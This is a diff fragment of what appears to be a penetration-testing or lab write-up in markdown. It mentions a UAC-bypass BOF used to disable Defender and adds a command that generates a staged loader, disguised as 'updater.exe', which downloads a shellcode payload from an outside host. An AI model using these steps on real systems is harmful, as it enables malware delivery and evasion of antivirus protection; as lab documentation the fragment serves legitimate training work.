@@ -363,6 +363,12 @@ Finished
 I can use `uacbypass` BOF to disable defender
 
 ```python
+❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe
+```
+
+Ill then generate another staged, this time an EXE
+
+```python
 
 ```
 
